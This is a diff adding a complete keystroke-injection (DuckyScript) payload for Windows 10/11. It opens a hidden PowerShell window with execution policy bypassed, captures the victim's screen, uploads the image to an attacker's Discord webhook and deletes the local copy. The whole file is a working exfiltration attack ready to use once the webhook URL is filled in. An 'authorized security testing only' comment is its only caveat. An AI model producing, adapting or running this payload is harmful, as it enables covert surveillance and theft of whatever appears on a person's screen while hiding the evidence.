@@ -1,0 +1,54 @@
+REM Discord Webhook Screenshot Exfiltration
+REM Takes screenshot and sends to Discord
+REM Target: Windows 10/11
+REM NOTE: For authorized security testing only
+REM REPLACE THE WEBHOOK URL WITH YOUR OWN!
+
+DELAY 2000
+GUI r
+DELAY 500
+STRING powershell -WindowStyle Hidden -ExecutionPolicy Bypass
+ENTER
+DELAY 1000
+STRING $webhook = "YOUR_DISCORD_WEBHOOK_URL_HERE";
+ENTER
+REM Take screenshot
+STRING Add-Type -AssemblyName System.Windows.Forms,System.Drawing;
+ENTER
+STRING $screens = [System.Windows.Forms.Screen]::AllScreens;
+ENTER
+STRING $bounds = $screens[0].Bounds;
+ENTER
+STRING $bmp = New-Object System.Drawing.Bitmap $bounds.Width, $bounds.Height;
+ENTER
+STRING $graphics = [System.Drawing.Graphics]::FromImage($bmp);
+ENTER
+STRING $graphics.CopyFromScreen($bounds.Location, [System.Drawing.Point]::Empty, $bounds.Size);
+ENTER
+STRING $filepath = "$env:TEMP\screenshot.png";
+ENTER
+STRING $bmp.Save($filepath);
+ENTER
+STRING $graphics.Dispose();
+ENTER
+STRING $bmp.Dispose();
+ENTER
+REM Send to Discord
+STRING $fileContent = [System.IO.File]::ReadAllBytes($filepath);
+ENTER
+STRING $boundary = [System.Guid]::NewGuid().ToString();
+ENTER
+STRING $LF = "`r`n";
+ENTER
+STRING $bodyLines = ("--$boundary$LF", "Content-Disposition: form-data; name=`"file`"; filename=`"screenshot.png`"$LF", "Content-Type: application/octet-stream$LF$LF") -join '';
+ENTER
+STRING $bodyEnd = "$LF--$boundary--$LF";
+ENTER
+STRING $bodyBytes = [System.Text.Encoding]::UTF8.GetBytes($bodyLines) + $fileContent + [System.Text.Encoding]::UTF8.GetBytes($bodyEnd);
+ENTER
+STRING Invoke-RestMethod -Uri $webhook -Method Post -ContentType "multipart/form-data; boundary=$boundary" -Body $bodyBytes;
+ENTER
+STRING Remove-Item $filepath;
+ENTER
+STRING exit
+ENTER
